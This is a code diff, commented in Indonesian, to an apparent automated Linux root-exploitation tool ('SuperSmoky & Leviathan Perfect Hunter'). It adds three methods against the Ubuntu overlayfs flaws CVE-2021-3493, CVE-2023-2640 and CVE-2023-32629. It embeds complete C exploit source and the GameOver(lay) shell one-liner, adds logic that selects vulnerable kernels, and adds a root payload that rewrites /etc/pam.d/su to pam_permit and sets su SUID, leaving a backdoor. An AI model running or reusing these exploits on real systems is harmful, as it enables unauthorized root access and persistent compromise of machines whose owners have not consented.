@@ -7,6 +7,7 @@ import errno
 import fcntl
 import glob
 import os
+import re
 import select
 import shutil
 import signal
@@ -104,6 +105,10 @@ _TMP_PATTERNS = [
     "/tmp/.m65_*",   # M65 paket CVE lama
     "/tmp/.m66_*",   # M66 paket CVE lama
     "/tmp/exp_dir",  # M66 workdir p2588 (dibuat exploit di cwd)
+    "/tmp/.m67_*",   # M67 paket overlayfs Ubuntu
+    "/tmp/.m68_*",   # M68 paket overlayfs Ubuntu
+    "/tmp/.m69_*",   # M69 paket overlayfs Ubuntu
+    "/tmp/ovlcap",    # M67 workdir exploit 3493 (dir)
     "/tmp/.dw_*.py",  # M48 DirtyWrap script
     "/tmp/.passwd_backup",  # M9 FUSE passwd backup
     "/tmp/.passwd_new",     # M9 FUSE passwd baru
@@ -4281,6 +4286,11 @@ _CVE_FIX = {
     "CVE-2017-11176": {"mainline": (4, 12, 0), "stable": {}},
     "CVE-2021-22555": {"mainline": (5, 12, 0), "stable": {}},
     "CVE-2022-2588": {"mainline": (5, 19, 0), "stable": {}},
+    # --- paket overlayfs Ubuntu (M67-M69): fix di paket kernel Ubuntu,
+    #     bukan upstream -> _vendor_patched pakai changelog (stable kosong)
+    "CVE-2021-3493": {"mainline": None, "stable": {}},
+    "CVE-2023-2640": {"mainline": None, "stable": {}},
+    "CVE-2023-32629": {"mainline": None, "stable": {}},
 }
 
 # RHEL/Rocky/Alma 8.10 (4.18.0-553.N.M): (553,N,M) pertama yang berisi fix.
@@ -100984,6 +100994,437 @@ def try_cve_2022_2588():
     return False
 
 
+# --------------------------------------------------
+# PAKET OVERLAYFS UBUNTU (M67-M69) - sisipkan setelah M66:
+#   M67 CVE-2021-3493  - capability via overlay (Ubuntu patch ovl_permission)
+#   M68 CVE-2023-2640  - GameOver(lay) bagian 1
+#   M69 CVE-2023-32629 - GameOver(lay) bagian 2
+#   Ketiganya HANYA kernel ABI Ubuntu; tabel fix resmi ubuntu.com. Seri
+#   lain / kernel sudah fix = skip. Kalau pun dipaksa, exploit gagal
+#   bersih (mount/setxattr EPERM) - tanpa risiko crash.
+# --------------------------------------------------
+
+# Tabel fix ubuntu.com: seri kernel -> (rev ABI, rev SRM) minimal berisi fix.
+# None = seri terdampak tapi tak pernah dapat fix (EOL / tak di-fix).
+_OVL_FIX_3493 = {(4, 4): (209, 241), (4, 15): (142, 146),
+                 (5, 3): (73, 69), (5, 4): (72, 80), (5, 8): (50, 56)}
+_OVL_FIX_2640 = {(6, 2): (26, 26), (5, 15): (177, 187),
+                 (5, 4): None, (5, 19): None,
+                 (4, 15): None, (4, 4): None, (3, 13): None}
+_OVL_FIX_32629 = {(6, 2): (26, 26), (5, 15): (177, 187),
+                  (5, 4): (155, 172), (5, 19): None}
+
+
+def _ubuntu_ovl_rev(release=None):
+    """((maj, min), (rev_abi, rev_srm)) dari release kernel ABI Ubuntu.
+
+    '5.15.0-177.187-generic' -> ((5, 15), (177, 187))
+    '4.15.0-142-generic'     -> ((4, 15), (142, 0))
+    Return None kalau bukan format ABI Ubuntu (kernel vanilla/dst).
+    """
+    rel = release or os.uname().release
+    m = re.match(r"^(\d+)\.(\d+)\.\d+-([0-9]+(?:\.[0-9]+)*)-", rel)
+    if not m:
+        return None
+    rev = [int(x) for x in m.group(3).split(".")]
+    while len(rev) < 2:
+        rev.append(0)
+    return (int(m.group(1)), int(m.group(2))), (rev[0], rev[1])
+
+
+def _ubuntu_ovl_skip(cve, table, release=None):
+    """(True, alasan) kalau method harus dilewati; (False, alasan) = layak jalan.
+
+    Urutan: distro harus Ubuntu -> format ABI Ubuntu -> changelog paket
+    (_vendor_patched) -> tabel fix resmi ubuntu.com (seri absen = tak
+    terdampak menurut halaman CVE ubuntu.com).
+    """
+    if _os_release_id() != "ubuntu":
+        return True, "bukan Ubuntu (os-release ID=%s)" % (_os_release_id() or "?")
+    rel = release or os.uname().release
+    parsed = _ubuntu_ovl_rev(rel)
+    if not parsed:
+        return True, "kernel bukan ABI Ubuntu (%s)" % rel
+    if _vendor_patched(cve) is True:
+        return True, "changelog paket kernel menyebut fix %s" % cve
+    seri, rev = parsed
+    if seri not in table:
+        return True, "seri %d.%d tidak terdampak %s (tabel ubuntu.com)" % (
+            seri[0], seri[1], cve)
+    need = table[seri]
+    if need is None:
+        return False, "terdampak; ubuntu.com tak pernah rilis fix (%s)" % cve
+    if rev >= need:
+        return True, "kernel %s >= fix Ubuntu %d.%d.%d.%d (%s)" % (
+            rel, seri[0], seri[1], need[0], need[1], cve)
+    return False, "di bawah fix: rev %d.%d < %d.%d (%s)" % (
+        rev[0], rev[1], need[0], need[1], cve)
+
+
+def _ubuntu_ovl_deps(tag, tools=()):
+    """(True, alasan) kalau prasyarat exploit overlayfs Ubuntu tak lengkap."""
+    st, det = userns_status()
+    if st != "ok":
+        return True, "butuh unpriv user namespace (status: %s %s)" % (st, det)
+    try:
+        with open("/proc/filesystems") as f:
+            if "overlay" not in f.read():
+                return True, "overlayfs tak ada di kernel ini"
+    except OSError:
+        pass
+    try:
+        with open("/proc/sys/user/max_user_namespaces") as f:
+            if int(f.read().strip()) <= 0:
+                return True, "max_user_namespaces=0"
+    except (OSError, ValueError):
+        pass
+    for t in ("unshare",) + tuple(tools):
+        if not _which_tool(t):
+            return True, "binary %s tidak ada" % t
+    # hasil exploit (file capability / SUID bash) menempel di /tmp & /var/tmp
+    for mnt in ("/tmp", "/var/tmp"):
+        try:
+            r = subprocess.run(["findmnt", "-no", "OPTIONS", "-T", mnt],
+                               stdout=subprocess.PIPE, stderr=subprocess.DEVNULL,
+                               timeout=5)
+            if "nosuid" in (r.stdout or b"").decode(errors="replace").split(","):
+                return True, "%s ter-mount nosuid" % mnt
+        except Exception:
+            pass  # findmnt tak ada -> biarkan (exploit self-verifying)
+    return False, ""
+
+
+def _oldexp_backup_pam(tag):
+    """Backup /etc/pam.d/su sebelum root_cmd exploit mengganti pam_rootok."""
+    for bak in ("/dev/shm/.%s_pam.bak" % tag, "/tmp/.%s_pam.bak" % tag):
+        try:
+            with open("/etc/pam.d/su", "rb") as src, open(bak, "wb") as dst:
+                dst.write(src.read())
+            log("[*] backup /etc/pam.d/su -> %s" % bak)
+            return bak
+        except OSError:
+            continue
+    log("[!] backup /etc/pam.d/su gagal - lanjut tanpa backup")
+    return ""
+
+
+def _ovl_sh_run(tag, sh_src, timeout=180):
+    """Jalankan sumber shell embedded (GameOver(lay)) - pola _oldexp_run.
+
+    cwd = /tmp/.<tag>_work (script membuat dir overlay relatif l/u/w/m);
+    stdin = perintah root (patch pam su + tulis proof). Return (ran, out).
+    """
+    rnd = "%08x" % (os.getpid() ^ int(time.time()))
+    sh_path = "/tmp/.%s_%s.sh" % (tag, rnd)
+    workdir = "/tmp/.%s_work" % tag
+    proof = "/tmp/.%s_proof" % tag
+    _dirtywrap_cleanup(proof)
+    pre_bash = os.path.exists("/var/tmp/bash")
+    try:
+        with open(sh_path, "w", encoding="utf-8") as f:
+            f.write(sh_src)
+        os.chmod(sh_path, 0o700)
+        if not os.path.isdir(workdir):
+            os.makedirs(workdir)
+    except OSError as e:
+        return False, "tulis sumber: %s" % e
+    root_cmd = ("sed -i 's/pam_rootok\\.so/pam_permit.so/' /etc/pam.d/su 2>/dev/null; "
+                "chmod 4755 /usr/bin/su /bin/su 2>/dev/null; "
+                "id > %s 2>&1; echo %s_ROOT_OK >> %s; exit"
+                % (proof, tag.upper(), proof))
+    out = ""
+    try:
+        p = subprocess.Popen(["/bin/sh", sh_path], stdin=subprocess.PIPE,
+                             stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
+                             cwd=workdir, start_new_session=True)
+        try:
+            o, _ = p.communicate(root_cmd.encode(), timeout=timeout)
+        except subprocess.TimeoutExpired:
+            try:
+                os.killpg(os.getpgid(p.pid), signal.SIGKILL)
+            except OSError:
+                p.kill()
+            try:
+                o, _ = p.communicate(timeout=10)
+            except Exception:
+                o = b""
+            out += "\n[timeout %ds - proses dibunuh]" % timeout
+        out += (o or b"").decode(errors="replace")
+    except OSError as e:
+        out += "\nrun: %s" % e
+    _dirtywrap_cleanup(sh_path)
+    # bersihkan sisa dir overlay + bash SUID kalau exploit gagal di tengah
+    for name in ("l", "u", "w", "m"):
+        shutil.rmtree(os.path.join(workdir, name), ignore_errors=True)
+    shutil.rmtree(workdir, ignore_errors=True)
+    if not pre_bash and os.path.isfile("/var/tmp/bash"):
+        try:
+            os.remove("/var/tmp/bash")
+        except OSError:
+            pass
+    return True, out
+
+
+# --- sumber exploit tertanam (gcc / bash -n terverifikasi) ---
+CVE_2021_3493_C = r'''#define _GNU_SOURCE
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+#include <fcntl.h>
+#include <err.h>
+#include <errno.h>
+#include <sched.h>
+#include <sys/types.h>
+#include <sys/stat.h>
+#include <sys/wait.h>
+#include <sys/mount.h>
+
+//#include <attr/xattr.h>
+//#include <sys/xattr.h>
+int setxattr(const char *path, const char *name, const void *value, size_t size, int flags);
+
+
+#define DIR_BASE    "./ovlcap"
+#define DIR_WORK    DIR_BASE "/work"
+#define DIR_LOWER   DIR_BASE "/lower"
+#define DIR_UPPER   DIR_BASE "/upper"
+#define DIR_MERGE   DIR_BASE "/merge"
+#define BIN_MERGE   DIR_MERGE "/magic"
+#define BIN_UPPER   DIR_UPPER "/magic"
+
+
+static void xmkdir(const char *path, mode_t mode)
+{
+    if (mkdir(path, mode) == -1 && errno != EEXIST)
+        err(1, "mkdir %s", path);
+}
+
+static void xwritefile(const char *path, const char *data)
+{
+    int fd = open(path, O_WRONLY);
+    if (fd == -1)
+        err(1, "open %s", path);
+    ssize_t len = (ssize_t) strlen(data);
+    if (write(fd, data, len) != len)
+        err(1, "write %s", path);
+    close(fd);
+}
+
+static void xcopyfile(const char *src, const char *dst, mode_t mode)
+{
+    int fi, fo;
+
+    if ((fi = open(src, O_RDONLY)) == -1)
+        err(1, "open %s", src);
+    if ((fo = open(dst, O_WRONLY | O_CREAT, mode)) == -1)
+        err(1, "open %s", dst);
+
+    char buf[4096];
+    ssize_t rd, wr;
+
+    for (;;) {
+        rd = read(fi, buf, sizeof(buf));
+        if (rd == 0) {
+            break;
+        } else if (rd == -1) {
+            if (errno == EINTR)
+                continue;
+            err(1, "read %s", src);
+        }
+
+        char *p = buf;
+        while (rd > 0) {
+            wr = write(fo, p, rd);
+            if (wr == -1) {
+                if (errno == EINTR)
+                    continue;
+                err(1, "write %s", dst);
+            }
+            p += wr;
+            rd -= wr;
+        }
+    }
+
+    close(fi);
+    close(fo);
+}
+
+static int exploit()
+{
+    char buf[4096];
+
+    sprintf(buf, "rm -rf '%s/'", DIR_BASE);
+    system(buf);
+
+    xmkdir(DIR_BASE, 0777);
+    xmkdir(DIR_WORK,  0777);
+    xmkdir(DIR_LOWER, 0777);
+    xmkdir(DIR_UPPER, 0777);
+    xmkdir(DIR_MERGE, 0777);
+
+    uid_t uid = getuid();
+    gid_t gid = getgid();
+
+    if (unshare(CLONE_NEWNS | CLONE_NEWUSER) == -1)
+        err(1, "unshare");
+
+    xwritefile("/proc/self/setgroups", "deny");
+
+    sprintf(buf, "0 %d 1", uid);
+    xwritefile("/proc/self/uid_map", buf);
+
+    sprintf(buf, "0 %d 1", gid);
+    xwritefile("/proc/self/gid_map", buf);
+
+    sprintf(buf, "lowerdir=%s,upperdir=%s,workdir=%s", DIR_LOWER, DIR_UPPER, DIR_WORK);
+    if (mount("overlay", DIR_MERGE, "overlay", 0, buf) == -1)
+        err(1, "mount %s", DIR_MERGE);
+
+    // all+ep
+    char cap[] = "\x01\x00\x00\x02\xff\xff\xff\xff\x00\x00\x00\x00\xff\xff\xff\xff\x00\x00\x00\x00";
+
+    xcopyfile("/proc/self/exe", BIN_MERGE, 0777);
+    if (setxattr(BIN_MERGE, "security.capability", cap, sizeof(cap) - 1, 0) == -1)
+        err(1, "setxattr %s", BIN_MERGE);
+
+    return 0;
+}
+
+int main(int argc, char *argv[])
+{
+    if (strstr(argv[0], "magic") || (argc > 1 && !strcmp(argv[1], "shell"))) {
+        setuid(0);
+        setgid(0);
+        execl("/bin/bash", "/bin/bash", "--norc", "--noprofile", "-i", NULL);
+        err(1, "execl /bin/bash");
+    }
+
+    pid_t child = fork();
+    if (child == -1)
+        err(1, "fork");
+
+    if (child == 0) {
+        _exit(exploit());
+    } else {
+        waitpid(child, NULL, 0);
+    }
+
+    execl(BIN_UPPER, BIN_UPPER, "shell", NULL);
+    err(1, "execl %s", BIN_UPPER);
+}
+'''
+
+GOVLAY_SH = r'''#!/bin/bash
+
+# CVE-2023-2640 CVE-2023-32629: GameOver(lay) Ubuntu Privilege Escalation
+# by g1vi https://github.com/g1vi
+# October 2023
+
+echo "[+] You should be root now"
+echo "[+] Type 'exit' to finish and leave the house cleaned"
+
+unshare -rm sh -c "mkdir l u w m && cp /u*/b*/p*3 l/;setcap cap_setuid+eip l/python3;mount -t overlay overlay -o rw,lowerdir=l,upperdir=u,workdir=w m && touch m/*;" && u/python3 -c 'import os;os.setuid(0);os.system("cp /bin/bash /var/tmp/bash && chmod 4755 /var/tmp/bash && /var/tmp/bash -p && rm -rf l m u w /var/tmp/bash")'
+'''
+
+
+def try_cve_2021_3493():
+    log("\n[=== METHOD 67: CVE-2021-3493 (Ubuntu OverlayFS capability) ===]")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    if not _oldexp_arch_ok("M67"):
+        return False
+    skip, why = _ubuntu_ovl_skip("CVE-2021-3493", _OVL_FIX_3493)
+    if skip:
+        log("[-] CVE-2021-3493 - dilewati: %s" % why)
+        return False
+    log("[*] target vulnerable (%s): %s" % ("CVE-2021-3493", why))
+    if not shutil.which("gcc"):
+        log("[-] gcc tidak ada - dilewati")
+        return False
+    skip, why = _ubuntu_ovl_deps("m67")
+    if skip:
+        log("[-] CVE-2021-3493 - dilewati: %s" % why)
+        return False
+    _oldexp_backup_pam("m67")
+    ok, out = _oldexp_run("m67", CVE_2021_3493_C, ["-O2", "-w"], timeout=300)
+    if not ok:
+        log("[-] compile gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    good, proof = _oldexp_ok("m67")
+    if good:
+        log("[+++] CVE-2021-3493 sukses - bukti uid=0(root) di /tmp/.m67_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2021-3493 gagal (kernel mungkin sudah fix / exploit tak cocok)")
+    return False
+
+
+def try_cve_2023_2640():
+    log("\n[=== METHOD 68: CVE-2023-2640 (GameOver(lay) Ubuntu overlayfs) ===]")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    skip, why = _ubuntu_ovl_skip("CVE-2023-2640", _OVL_FIX_2640)
+    if skip:
+        log("[-] CVE-2023-2640 - dilewati: %s" % why)
+        return False
+    log("[*] target vulnerable (CVE-2023-2640): %s" % why)
+    skip, why = _ubuntu_ovl_deps("m68", tools=("setcap", "python3"))
+    if skip:
+        log("[-] CVE-2023-2640 - dilewati: %s" % why)
+        return False
+    _oldexp_backup_pam("m68")
+    ran, out = _ovl_sh_run("m68", GOVLAY_SH)
+    if not ran:
+        log("[-] jalankan gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    good, proof = _oldexp_ok("m68")
+    if good:
+        log("[+++] CVE-2023-2640 sukses - bukti uid=0(root) di /tmp/.m68_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2023-2640 gagal (kernel mungkin sudah fix / exploit tak cocok)")
+    return False
+
+
+def try_cve_2023_32629():
+    log("\n[=== METHOD 69: CVE-2023-32629 (GameOver(lay) Ubuntu overlayfs) ===]")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    skip, why = _ubuntu_ovl_skip("CVE-2023-32629", _OVL_FIX_32629)
+    if skip:
+        log("[-] CVE-2023-32629 - dilewati: %s" % why)
+        return False
+    log("[*] target vulnerable (CVE-2023-32629): %s" % why)
+    skip, why = _ubuntu_ovl_deps("m69", tools=("setcap", "python3"))
+    if skip:
+        log("[-] CVE-2023-32629 - dilewati: %s" % why)
+        return False
+    _oldexp_backup_pam("m69")
+    ran, out = _ovl_sh_run("m69", GOVLAY_SH)
+    if not ran:
+        log("[-] jalankan gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    good, proof = _oldexp_ok("m69")
+    if good:
+        log("[+++] CVE-2023-32629 sukses - bukti uid=0(root) di /tmp/.m69_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2023-32629 gagal (kernel mungkin sudah fix / exploit tak cocok)")
+    return False
+
 def main():
     log("=" * 55)
     log("  SuperSmoky & Leviathan Perfect Hunter")
@@ -101104,6 +101545,9 @@ def main():
         ("M64", try_cve_2017_6074, True, False),
         ("M65", try_cve_2016_9793, True, False),
         ("M66", try_cve_2022_2588, True, False),
+        ("M67", try_cve_2021_3493, True, False),
+        ("M68", try_cve_2023_2640, True, False),
+        ("M69", try_cve_2023_32629, True, False),
     ]
     for name, fn, needs_suid, needs_cf in methods:
         if needs_suid and suid_blockers:
